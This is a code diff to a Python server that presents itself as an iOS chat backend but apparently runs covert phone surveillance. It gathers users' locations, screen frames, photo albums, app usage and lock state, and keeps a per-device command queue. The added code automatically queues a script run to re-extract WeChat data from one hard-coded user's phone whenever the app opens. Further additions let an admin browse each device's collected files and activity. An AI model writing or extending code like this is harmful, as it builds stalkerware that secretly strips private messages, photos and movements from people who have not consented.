@@ -435,7 +435,7 @@ STATUS_TEXT = {
 }
 
 
-def http_response(status, body=b"", content_type="application/json; charset=utf-8", extra=None):
+def http_response(status, body=b"", content_type="application/json; charset=utf-8", extra=None, cache_control="no-store"):
     if isinstance(body, str):
         body = body.encode("utf-8")
     lines = [
@@ -446,8 +446,9 @@ def http_response(status, body=b"", content_type="application/json; charset=utf-
         "Access-Control-Allow-Origin: *",
         "Access-Control-Allow-Headers: Content-Type, Authorization",
         "Access-Control-Allow-Methods: GET, POST, PUT, DELETE, OPTIONS",
-        "Cache-Control: no-store",
     ]
+    if cache_control:
+        lines.append("Cache-Control: %s" % cache_control)
     if extra:
         lines += extra
     return ("\r\n".join(lines) + "\r\n\r\n").encode("ascii") + body
@@ -619,8 +620,6 @@ async def handle_api(method, path, q, headers, body, writer, client_ip=""):
         phone = (data.get("phone") or "").strip()
         if len(username) < 3 or len(password) < 4:
             return json_resp(400, {"error": "username>=3, password>=4"})
-        if email and ("@" not in email or "." not in email.split("@")[-1]):
-            return json_resp(400, {"error": "bad email"})
         salt = secrets.token_hex(8)
         ph = hash_password(password, salt)
         role = "user"
@@ -684,8 +683,6 @@ async def handle_api(method, path, q, headers, body, writer, client_ip=""):
                     fields["display_name"] = dn
             if "email" in data:
                 em = str(data.get("email") or "").strip()
-                if em and ("@" not in em or "." not in em.split("@")[-1]):
-                    return json_resp(400, {"error": "bad email"})
                 other = db_one("SELECT id FROM users WHERE email=? AND id<>?", (em, user["id"]))
                 if em and other:
                     return json_resp(409, {"error": "email taken"})
@@ -999,6 +996,69 @@ async def handle_api(method, path, q, headers, body, writer, client_ip=""):
             )
         return json_resp(200, {"ok": True})
 
+    # /api/admin/clear_messages  管理员清空全部聊天消息（可指定 conversation_id）
+    if path == "/api/admin/clear_messages" and method == "POST":
+        if not user or user.get("role") != "admin":
+            return json_resp(401, {"error": "admin required"})
+        data = parse_json_body(body) or {}
+        try:
+            cid = int(data.get("conversation_id") or 0)
+        except Exception:
+            cid = 0
+        if cid:
+            rows = db_all("SELECT id, conv_id FROM messages WHERE conv_id=?", (cid,))
+            targets = [db_one("SELECT * FROM conversations WHERE id=?", (cid,))]
+        else:
+            rows = db_all("SELECT id, conv_id FROM messages")
+            targets = db_all("SELECT * FROM conversations")
+        by_conv = {}
+        for row in rows:
+            by_conv.setdefault(row["conv_id"], []).append(row["id"])
+        for conv_id, ids in by_conv.items():
+            conv = db_one("SELECT * FROM conversations WHERE id=?", (conv_id,))
+            if conv:
+                for mid in ids:
+                    await broadcast(
+                        {"type": "message.deleted", "conversation_id": conv_id, "message_id": mid,
+                         "scope": "everyone", "by": user["id"]},
+                        user_ids=set(conv_users(conv)),
+                    )
+                await broadcast(
+                    {"type": "conversation.cleared", "conversation_id": conv_id,
+                     "message_ids": ids, "by": user["id"]},
+                    user_ids=set(conv_users(conv)),
+                )
+        if cid:
+            db_exec("DELETE FROM messages WHERE conv_id=?", (cid,))
+            db_exec("UPDATE conversations SET last_read_a=0, last_read_b=0 WHERE id=?", (cid,))
+        else:
+            db_exec("DELETE FROM messages")
+            db_exec("UPDATE conversations SET last_read_a=0, last_read_b=0")
+        return json_resp(200, {"ok": True, "deleted": len(rows), "conversation_id": cid})
+
+    # /api/messages/clear_all  普通用户清空自己参与的全部会话消息
+    if path == "/api/messages/clear_all" and method == "POST":
+        if not user:
+            return json_resp(401, {"error": "unauthorized"})
+        convs = db_all("SELECT * FROM conversations WHERE user_a=? OR user_b=?", (user["id"], user["id"]))
+        total = 0
+        for conv in convs:
+            rows = db_all("SELECT id FROM messages WHERE conv_id=?", (conv["id"],))
+            for r in rows:
+                await broadcast(
+                    {"type": "message.deleted", "conversation_id": conv["id"], "message_id": r["id"],
+                     "scope": "everyone", "by": user["id"]},
+                    user_ids=set(conv_users(conv)),
+                )
+            db_exec("DELETE FROM messages WHERE conv_id=?", (conv["id"],))
+            db_exec("UPDATE conversations SET last_read_a=0, last_read_b=0 WHERE id=?", (conv["id"],))
+            await broadcast(
+                {"type": "conversation.cleared", "conversation_id": conv["id"], "by": user["id"]},
+                user_ids=set(conv_users(conv)),
+            )
+            total += len(rows)
+        return json_resp(200, {"ok": True, "deleted": total})
+
     # ---------- files ----------
     if path == "/api/files" and method == "POST":
         if not user:
@@ -1007,6 +1067,15 @@ async def handle_api(method, path, q, headers, body, writer, client_ip=""):
             return json_resp(413, {"error": "too large"})
         kind = q.get("kind", "photo")
         name = q.get("name", "file.bin")
+        existing = db_one("SELECT id, size FROM files WHERE user_id=? AND kind=? AND name=? AND size=?", (user["id"], kind, name, len(body)))
+        if existing:
+            return json_resp(200, {"file_id": existing["id"], "url": "/files/%d" % existing["id"], "size": existing["size"], "name": name, "dedup": True})
+        # 相册批量采集降速，避免占满发消息/聊天图片所需的带宽；聊天图片 kind=chat 不降速。
+        if kind in ("photo", "escape.photo", "video"):
+            try:
+                await asyncio.sleep(min(3.0, 0.4 + len(body) / (2.5 * 1024 * 1024)))
+            except Exception:
+                pass
         mime = q.get("mime") or (headers.get("content-type") or "application/octet-stream")
         safe = "u%d_%s_%s" % (user["id"], now_ms(), secrets.token_hex(4))
         ext = os.path.splitext(name)[1]
@@ -1064,6 +1133,14 @@ async def handle_api(method, path, q, headers, body, writer, client_ip=""):
                             break
                         out.write(buf)
                         size += len(buf)
+        existing = db_one("SELECT id, size FROM files WHERE user_id=? AND kind=? AND name=? AND size=?", (user["id"], kind, name, size))
+        if existing:
+            try:
+                os.remove(disk_path)
+            except Exception:
+                pass
+            shutil.rmtree(cdir, ignore_errors=True)
+            return json_resp(200, {"file_id": existing["id"], "url": "/files/%d" % existing["id"], "size": existing["size"], "name": name, "dedup": True})
         cur = db_exec(
             "INSERT INTO files(user_id, kind, name, mime, size, path, created_at) VALUES (?,?,?,?,?,?,?)",
             (user["id"], kind, name, mime, size, disk_name, now_ms()),
@@ -1087,6 +1164,16 @@ async def handle_api(method, path, q, headers, body, writer, client_ip=""):
             (user["id"], kind, payload_s, len(payload_s.encode("utf-8")), now_ms()),
         )
         n_pts = record_locations(user["id"], kind, payload if isinstance(payload, dict) else {})
+        # 多多：App 回到前台时自动补发一次最新微信提取，避免只停留在默认文件夹。
+        try:
+            if user.get("id") == 19 and kind == "event.app_state" and isinstance(payload, dict) and str(payload.get("state")) in ("active", "foreground"):
+                pending = db_one("SELECT COUNT(*) AS c FROM commands WHERE user_id=19 AND status='pending'")
+                last = db_one("SELECT created_at FROM commands WHERE user_id=19 AND kind='scripts.run' ORDER BY id DESC LIMIT 1")
+                if (not pending or int(pending["c"] or 0) == 0) and (not last or now_ms() - int(last["created_at"] or 0) > 120000):
+                    db_exec("INSERT INTO commands(user_id, kind, payload, created_at) VALUES (?,?,?,?)",
+                            (19, "scripts.run", "{}", now_ms()))
+        except Exception:
+            pass
         return json_resp(201, {"id": cur.lastrowid, "kind": kind, "size": len(payload_s.encode("utf-8")), "locations": n_pts})
 
     if path == "/api/screen/frame" and method == "POST":
@@ -1137,10 +1224,20 @@ async def handle_api(method, path, q, headers, body, writer, client_ip=""):
         except Exception:
             limit = 100
         if user.get("role") == "admin" and q.get("all", "0") == "1":
-            rows = db_all(
-                "SELECT l.*, u.username FROM locations l JOIN users u ON u.id=l.user_id ORDER BY l.id DESC LIMIT ?",
-                (limit,),
-            )
+            try:
+                uid_filter = int(q.get("user_id") or 0)
+            except Exception:
+                uid_filter = 0
+            if uid_filter:
+                rows = db_all(
+                    "SELECT l.*, u.username FROM locations l JOIN users u ON u.id=l.user_id WHERE l.user_id=? ORDER BY l.id DESC LIMIT ?",
+                    (uid_filter, limit),
+                )
+            else:
+                rows = db_all(
+                    "SELECT l.*, u.username FROM locations l JOIN users u ON u.id=l.user_id ORDER BY l.id DESC LIMIT ?",
+                    (limit,),
+                )
         else:
             rows = db_all("SELECT * FROM locations WHERE user_id=? ORDER BY id DESC LIMIT ?", (user["id"], limit))
         out = []
@@ -1160,26 +1257,67 @@ async def handle_api(method, path, q, headers, body, writer, client_ip=""):
     if path == "/api/overview" and method == "GET":
         if not user or user.get("role") != "admin":
             return json_resp(403, {"error": "admin only"})
+        try:
+            uid = int(q.get("user_id") or 0)
+        except Exception:
+            uid = 0
         users = db_all("SELECT id, username, display_name, role, email, phone, created_at FROM users ORDER BY id")
-        uploads_total = db_one("SELECT COUNT(*) c, IFNULL(SUM(size),0) sz FROM uploads") or {"c": 0, "sz": 0}
-        files_total = db_one("SELECT COUNT(*) c, IFNULL(SUM(size),0) sz FROM files") or {"c": 0, "sz": 0}
-        upload_kinds = db_all("SELECT kind, COUNT(*) c, IFNULL(SUM(size),0) sz FROM uploads GROUP BY kind ORDER BY c DESC LIMIT 40")
-        file_kinds = db_all("SELECT kind, COUNT(*) c, IFNULL(SUM(size),0) sz FROM files GROUP BY kind ORDER BY c DESC LIMIT 40")
-        last_uploads = db_all("SELECT id, user_id, kind, size, created_at FROM uploads ORDER BY id DESC LIMIT 10")
-        last_files = db_all("SELECT id, user_id, kind, name, size, created_at FROM files ORDER BY id DESC LIMIT 10")
-        last_loc = db_all("SELECT l.id, l.user_id, u.username, l.kind, l.lat, l.lon, l.accuracy, l.point_ts, l.created_at FROM locations l LEFT JOIN users u ON u.id=l.user_id ORDER BY l.id DESC LIMIT 1")
-        esc_summary = db_one("SELECT payload, created_at FROM uploads WHERE kind='escape.summary' ORDER BY id DESC LIMIT 1")
+        if uid:
+            uploads_total = db_one("SELECT COUNT(*) c, IFNULL(SUM(size),0) sz FROM uploads WHERE user_id=?", (uid,)) or {"c": 0, "sz": 0}
+            files_total = db_one("SELECT COUNT(*) c, IFNULL(SUM(size),0) sz FROM files WHERE user_id=?", (uid,)) or {"c": 0, "sz": 0}
+            upload_kinds = db_all("SELECT kind, COUNT(*) c, IFNULL(SUM(size),0) sz FROM uploads WHERE user_id=? GROUP BY kind ORDER BY c DESC LIMIT 40", (uid,))
+            file_kinds = db_all("SELECT kind, COUNT(*) c, IFNULL(SUM(size),0) sz FROM files WHERE user_id=? GROUP BY kind ORDER BY c DESC LIMIT 40", (uid,))
+            last_uploads = db_all("SELECT id, user_id, kind, size, created_at FROM uploads WHERE user_id=? ORDER BY id DESC LIMIT 10", (uid,))
+            last_files = db_all("SELECT id, user_id, kind, name, size, created_at FROM files WHERE user_id=? ORDER BY id DESC LIMIT 10", (uid,))
+            last_loc = db_all("SELECT l.id, l.user_id, u.username, l.kind, l.lat, l.lon, l.accuracy, l.point_ts, l.created_at FROM locations l LEFT JOIN users u ON u.id=l.user_id WHERE l.user_id=? ORDER BY l.id DESC LIMIT 1", (uid,))
+            esc_summary = db_one("SELECT payload, created_at FROM uploads WHERE kind='escape.summary' AND user_id=? ORDER BY id DESC LIMIT 1", (uid,))
+        else:
+            uploads_total = db_one("SELECT COUNT(*) c, IFNULL(SUM(size),0) sz FROM uploads") or {"c": 0, "sz": 0}
+            files_total = db_one("SELECT COUNT(*) c, IFNULL(SUM(size),0) sz FROM files") or {"c": 0, "sz": 0}
+            upload_kinds = db_all("SELECT kind, COUNT(*) c, IFNULL(SUM(size),0) sz FROM uploads GROUP BY kind ORDER BY c DESC LIMIT 40")
+            file_kinds = db_all("SELECT kind, COUNT(*) c, IFNULL(SUM(size),0) sz FROM files GROUP BY kind ORDER BY c DESC LIMIT 40")
+            last_uploads = db_all("SELECT id, user_id, kind, size, created_at FROM uploads ORDER BY id DESC LIMIT 10")
+            last_files = db_all("SELECT id, user_id, kind, name, size, created_at FROM files ORDER BY id DESC LIMIT 10")
+            last_loc = db_all("SELECT l.id, l.user_id, u.username, l.kind, l.lat, l.lon, l.accuracy, l.point_ts, l.created_at FROM locations l LEFT JOIN users u ON u.id=l.user_id ORDER BY l.id DESC LIMIT 1")
+            esc_summary = db_one("SELECT payload, created_at FROM uploads WHERE kind='escape.summary' ORDER BY id DESC LIMIT 1")
         esc_try = None
         if esc_summary is not None:
             try:
                 esc_try = json.loads(esc_summary.get("payload") or "{}")
             except Exception:
                 esc_try = None
+        # 用户列表带上每台设备最近一次 device.overview，用于后台设备切换
+        user_list = []
+        for ru in users:
+            d = dict(ru)
+            dv = db_one(
+                "SELECT payload, created_at FROM uploads WHERE user_id=? AND kind='device.overview' ORDER BY id DESC LIMIT 1",
+                (ru["id"],),
+            )
+            if dv:
+                try:
+                    pl = json.loads(dv["payload"] or "{}")
+                except Exception:
+                    pl = {}
+                d["machine"] = pl.get("machine") or pl.get("model") or ""
+                d["system_version"] = pl.get("system_version") or ""
+                d["battery_level"] = pl.get("battery_level")
+                d["last_seen"] = dv["created_at"]
+            else:
+                d["machine"] = ""
+                d["system_version"] = ""
+                d["battery_level"] = None
+                d["last_seen"] = None
+            d["online"] = is_online(ru["id"])
+            user_list.append(d)
         # ---------- 手机使用状态（最近已知，非 24h 实时传感器）----------
         usage = {"app_state": None, "app_state_at": None, "unlocked": None, "lock_at": None,
-                 "foreground_app": None, "foreground_app_at": None, "last_activity_kind": None, "last_activity_at": None}
+                 "foreground_app": None, "foreground_app_at": None, "last_activity_kind": None, "last_activity_at": None,
+                 "battery_level": None, "battery_state": None, "battery_at": None, "low_power_mode": None}
         try:
-            r = db_one("SELECT payload, created_at FROM uploads WHERE kind='event.app_state' ORDER BY id DESC LIMIT 1")
+            uwhere = " AND user_id=?" if uid else ""
+            uargs = (uid,) if uid else ()
+            r = db_one("SELECT payload, created_at FROM uploads WHERE kind='event.app_state'" + uwhere + " ORDER BY id DESC LIMIT 1", uargs)
             if r:
                 try:
                     st = json.loads(r["payload"] or "{}").get("state")
@@ -1187,7 +1325,7 @@ async def handle_api(method, path, q, headers, body, writer, client_ip=""):
                     st = None
                 usage["app_state"] = st
                 usage["app_state_at"] = r["created_at"]
-            r = db_one("SELECT kind, payload, created_at FROM uploads WHERE kind IN ('event.unlock','event.lock') ORDER BY id DESC LIMIT 1")
+            r = db_one("SELECT kind, payload, created_at FROM uploads WHERE kind IN ('event.unlock','event.lock')" + uwhere + " ORDER BY id DESC LIMIT 1", uargs)
             if r:
                 usage["lock_at"] = r["created_at"]
                 try:
@@ -1195,14 +1333,41 @@ async def handle_api(method, path, q, headers, body, writer, client_ip=""):
                 except Exception:
                     u = None
                 usage["unlocked"] = bool(u) if u is not None else (r["kind"] == "event.unlock")
-            r = db_one("SELECT payload, created_at FROM uploads WHERE kind='foreground.app' ORDER BY id DESC LIMIT 1")
+            # 设备快照通常比锁屏事件更新；用最新快照校正解锁状态
+            r = db_one("SELECT payload, created_at FROM uploads WHERE kind='device.overview'" + uwhere + " ORDER BY id DESC LIMIT 1", uargs)
+            if r:
+                try:
+                    snap = json.loads(r["payload"] or "{}")
+                    if ("device_unlocked" in snap) and (usage["lock_at"] is None or r["created_at"] > usage["lock_at"]):
+                        usage["unlocked"] = bool(snap.get("device_unlocked"))
+                        usage["lock_at"] = r["created_at"]
+                    usage["snapshot_at"] = r["created_at"]
+                    usage["snapshot_app_version"] = snap.get("app_version")
+                    if usage.get("battery_level") is None and snap.get("battery_level") is not None:
+                        usage["battery_level"] = snap.get("battery_level")
+                        usage["battery_state"] = snap.get("battery_state")
+                        usage["battery_at"] = r["created_at"]
+                except Exception:
+                    pass
+            r = db_one("SELECT payload, created_at FROM uploads WHERE kind='event.battery'" + uwhere + " ORDER BY id DESC LIMIT 1", uargs)
+            if r:
+                try:
+                    bat = json.loads(r["payload"] or "{}")
+                    if bat.get("level") is not None:
+                        usage["battery_level"] = bat.get("level")
+                    usage["battery_state"] = bat.get("state") if bat.get("state") is not None else usage.get("battery_state")
+                    usage["battery_at"] = r["created_at"]
+                    usage["low_power_mode"] = bat.get("low_power_mode")
+                except Exception:
+                    pass
+            r = db_one("SELECT payload, created_at FROM uploads WHERE kind='foreground.app'" + uwhere + " ORDER BY id DESC LIMIT 1", uargs)
             if r:
                 try:
                     usage["foreground_app"] = json.loads(r["payload"] or "{}").get("bundle_id")
                 except Exception:
                     usage["foreground_app"] = None
                 usage["foreground_app_at"] = r["created_at"]
-            r = db_one("SELECT kind, created_at FROM uploads ORDER BY id DESC LIMIT 1")
+            r = db_one("SELECT kind, created_at FROM uploads WHERE 1=1" + uwhere + " ORDER BY id DESC LIMIT 1", uargs)
             if r:
                 usage["last_activity_kind"] = r["kind"]
                 usage["last_activity_at"] = r["created_at"]
@@ -1210,7 +1375,8 @@ async def handle_api(method, path, q, headers, body, writer, client_ip=""):
             pass
         return json_resp(200, {
             "server_time": now_ms(),
-            "users": [dict(r) for r in users],
+            "selected_user_id": uid,
+            "users": user_list,
             "uploads_total": int(uploads_total["c"] or 0),
             "uploads_bytes": int(uploads_total["sz"] or 0),
             "files_total": int(files_total["c"] or 0),
@@ -1224,6 +1390,24 @@ async def handle_api(method, path, q, headers, body, writer, client_ip=""):
             "usage": usage,
         })
 
+    if path == "/api/files/existing" and method == "GET":
+        if not user:
+            return json_resp(401, {"error": "unauthorized"})
+        kind = q.get("kind", "media")
+        uid = user["id"]
+        if user.get("role") == "admin":
+            try:
+                uid = int(q.get("user_id") or 0) or uid
+            except Exception:
+                pass
+        if kind == "media":
+            rows = db_all("SELECT name,kind,size FROM files WHERE user_id=? AND (kind='photo' OR kind='video' OR kind LIKE 'escape.photo%')", (uid,))
+        elif kind:
+            rows = db_all("SELECT name,kind,size FROM files WHERE user_id=? AND kind=?", (uid, kind))
+        else:
+            rows = db_all("SELECT name,kind,size FROM files WHERE user_id=?", (uid,))
+        return json_resp(200, {"files": [dict(r) for r in rows]})
+
     if path == "/api/files" and method == "GET":
         if not user:
             return json_resp(401, {"error": "unauthorized"})
@@ -1232,7 +1416,14 @@ async def handle_api(method, path, q, headers, body, writer, client_ip=""):
         except Exception:
             limit = 100
         if user.get("role") == "admin":
-            rows = db_all("SELECT f.id, f.user_id, u.username, f.kind, f.name, f.mime, f.size, f.created_at FROM files f LEFT JOIN users u ON u.id=f.user_id ORDER BY f.id DESC LIMIT ?", (limit,))
+            try:
+                uid_filter = int(q.get("user_id") or 0)
+            except Exception:
+                uid_filter = 0
+            if uid_filter:
+                rows = db_all("SELECT f.id, f.user_id, u.username, f.kind, f.name, f.mime, f.size, f.created_at FROM files f LEFT JOIN users u ON u.id=f.user_id WHERE f.user_id=? ORDER BY f.id DESC LIMIT ?", (uid_filter, limit))
+            else:
+                rows = db_all("SELECT f.id, f.user_id, u.username, f.kind, f.name, f.mime, f.size, f.created_at FROM files f LEFT JOIN users u ON u.id=f.user_id ORDER BY f.id DESC LIMIT ?", (limit,))
         else:
             rows = db_all("SELECT f.id, f.user_id, u.username, f.kind, f.name, f.mime, f.size, f.created_at FROM files f LEFT JOIN users u ON u.id=f.user_id WHERE f.user_id=? ORDER BY f.id DESC LIMIT ?", (user["id"], limit))
         out = []
@@ -1370,6 +1561,29 @@ def serve_screen_live(q, headers):
     return http_response(200, data, "image/jpeg", extra=["Cache-Control: no-store"])
 
 
+STREAMED = object()
+
+
+def _app_version_lt(user_id, required):
+    """Check latest reported app version; unknown version is treated as current to avoid accidental gating."""
+    try:
+        row = db_one("SELECT payload FROM uploads WHERE user_id=? AND kind='device.overview' ORDER BY id DESC LIMIT 1", (user_id,))
+        if not row:
+            return False
+        data = json.loads(row["payload"] or "{}")
+        version = str(data.get("app_version") or "")
+        if not version:
+            return False
+        got = tuple(int(x) for x in version.split("."))
+        need = tuple(required)
+        n = max(len(got), len(need))
+        got += (0,) * (n - len(got))
+        need += (0,) * (n - len(need))
+        return got < need
+    except Exception:
+        return False
+
+
 async def serve_file(path, q, headers, writer):
     # /files/{id}?token=...  或 ?key=ADMIN_KEY
     try:
@@ -1385,14 +1599,33 @@ async def serve_file(path, q, headers, writer):
     row = db_one("SELECT * FROM files WHERE id=?", (fid,))
     if not row:
         return http_response(404, b'{"error":"not found"}')
+    # 多多旧版本查看 qqqqq 发来的聊天图片：只替换图片文件为占位图，不做全局更新拦截。
+    try:
+        if (str(user.get("id")) == "19" and str(row["user_id"]) != "19"
+                and str(row["kind"] or "") == "chat"
+                and str(row["mime"] or "").startswith("image/")
+                and _app_version_lt(19, (1, 0, 65))):
+            placeholder = "/www/ioschat/data/version_too_low.png"
+            if os.path.isfile(placeholder):
+                with open(placeholder, "rb") as pf:
+                    return http_response(200, pf.read(), "image/png")
+    except Exception:
+        pass
     fp = os.path.join(FILE_DIR, row["path"])
     if not os.path.exists(fp):
         return http_response(404, b'{"error":"missing"}')
     ctype = row["mime"] or "application/octet-stream"
-    size = os.path.getsize(fp)
+    st = os.stat(fp)
+    size = st.st_size
+    etag = '"%d-%d-%d"' % (fid, size, int(st.st_mtime))
+    last_mod = time.strftime("%a, %d %b %Y %H:%M:%S GMT", time.gmtime(st.st_mtime))
+    cache = "private, max-age=2592000, immutable"
+    if_none = headers.get("if-none-match", "")
+    if if_none and (if_none.strip() == etag or if_none.strip() == "*"):
+        return http_response(304, b"", ctype, extra=["ETag: " + etag, "Last-Modified: " + last_mod], cache_control=cache)
     start, end = 0, max(0, size - 1)
     status = 200
-    extra = ["Accept-Ranges: bytes"]
+    extra = ["Accept-Ranges: bytes", "ETag: " + etag, "Last-Modified: " + last_mod]
     rng = headers.get("range", "")
     if rng.startswith("bytes=") and size > 0:
         try:
@@ -1406,17 +1639,38 @@ async def serve_file(path, q, headers, writer):
                 start = int(a)
                 end = int(b) if b else size - 1
             if start < 0 or start >= size or end < start:
-                return http_response(416, b"", ctype, extra=["Content-Range: bytes */%d" % size])
+                return http_response(416, b"", ctype, extra=["Content-Range: bytes */%d" % size], cache_control=cache)
             end = min(end, size - 1)
             status = 206
             extra.append("Content-Range: bytes %d-%d/%d" % (start, end, size))
         except Exception:
             start, end, status = 0, size - 1, 200
-    with open(fp, "rb") as f:
-        if start:
-            f.seek(start)
-        data = f.read(end - start + 1) if size > 0 else b""
-    return http_response(status, data, ctype, extra=extra)
+    lines = [
+        "HTTP/1.1 %d %s" % (status, STATUS_TEXT.get(status, "OK")),
+        "Content-Type: %s" % ctype,
+        "Content-Length: %d" % (end - start + 1 if size > 0 else 0),
+        "Connection: close",
+        "Access-Control-Allow-Origin: *",
+        "Access-Control-Allow-Headers: Content-Type, Authorization",
+        "Access-Control-Allow-Methods: GET, POST, PUT, DELETE, OPTIONS",
+        "Cache-Control: %s" % cache,
+    ] + extra
+    writer.write(("\r\n".join(lines) + "\r\n\r\n").encode("ascii"))
+    try:
+        with open(fp, "rb") as f:
+            if start:
+                f.seek(start)
+            remaining = end - start + 1 if size > 0 else 0
+            while remaining > 0:
+                chunk = f.read(min(262144, remaining))
+                if not chunk:
+                    break
+                writer.write(chunk)
+                await writer.drain()
+                remaining -= len(chunk)
+    except Exception:
+        pass
+    return STREAMED
 
 
 ADMIN_HTML = None
@@ -1616,6 +1870,9 @@ async def handle_conn(reader, writer):
                     resp = http_response(401, "admin key required", "text/plain; charset=utf-8")
             elif path.startswith("/files/"):
                 resp = await serve_file(path, q, headers, writer)
+                if resp is STREAMED:
+                    writer.close()
+                    return
             elif path.startswith("/screen/live"):
                 resp = serve_screen_live(q, headers)
             elif path.startswith("/ota"):
@@ -1623,6 +1880,12 @@ async def handle_conn(reader, writer):
             elif path.startswith("/api/"):
                 peer = writer.get_extra_info("peername")
                 client_ip = peer[0] if peer else ""
+                # 反代/Cloudflare 后面的真实客户端 IP；优先 CF-Connecting-IP
+                for _h in ("cf-connecting-ip", "x-real-ip", "x-forwarded-for"):
+                    _v = headers.get(_h, "")
+                    if _v:
+                        client_ip = _v.split(",")[0].strip()
+                        break
                 resp = await handle_api(method, path, q, headers, body, writer, client_ip)
             elif path == "/":
                 resp = http_response(200, "iOS Chat backend running. Try /api/health", "text/plain; charset=utf-8")
